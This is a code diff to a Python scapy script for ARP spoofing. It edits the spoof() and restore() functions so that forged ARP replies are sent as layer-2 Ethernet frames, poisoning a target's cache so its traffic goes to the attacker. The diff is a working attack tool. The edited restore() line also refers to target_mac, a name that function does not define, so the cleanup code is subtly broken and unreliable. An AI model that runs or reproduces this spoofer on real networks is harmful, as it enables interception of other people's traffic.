@@ -49,7 +49,7 @@ import sys
 import time
 
 try:
-    from scapy.all import ARP, Ether, srp, send, get_if_hwaddr, conf
+    from scapy.all import ARP, Ether, srp, sendp, get_if_hwaddr, conf
 except ImportError:
     sys.exit("[!] scapy is not installed. Run: pip install -r requirements.txt")
 
@@ -94,14 +94,14 @@ def spoof(target_ip: str, target_mac: str, spoof_ip: str, attacker_mac: str,
     Send ONE forged ARP reply telling <target_ip> that <spoof_ip> lives at the
     attacker's MAC. op=2 is an ARP reply (is-at).
     """
-    packet = ARP(
+    packet = Ether(dst=target_mac) / ARP(
         op=2,                 # 2 = is-at (reply)
         pdst=target_ip,       # who we lie to
         hwdst=target_mac,     # that host's real MAC
         psrc=spoof_ip,        # the IP we impersonate (e.g. the gateway)
         hwsrc=attacker_mac,   # our MAC -> cache gets poisoned to point at us
     )
-    send(packet, iface=iface, verbose=False)
+    sendp(packet, iface=iface, verbose=False)
 
 
 def restore(dst_ip: str, dst_mac: str, src_ip: str, src_mac: str,
@@ -110,8 +110,8 @@ def restore(dst_ip: str, dst_mac: str, src_ip: str, src_mac: str,
     Undo the poisoning by broadcasting the CORRECT mapping several times so
     both caches relearn the truth before we quit.
     """
-    packet = ARP(op=2, pdst=dst_ip, hwdst=dst_mac, psrc=src_ip, hwsrc=src_mac)
-    send(packet, iface=iface, count=count, verbose=False)
+    packet = Ether(dst=target_mac) / ARP(op=2, pdst=dst_ip, hwdst=dst_mac, psrc=src_ip, hwsrc=src_mac)
+    sendp(packet, iface=iface, count=count, verbose=False)
 
 
 def main() -> None:
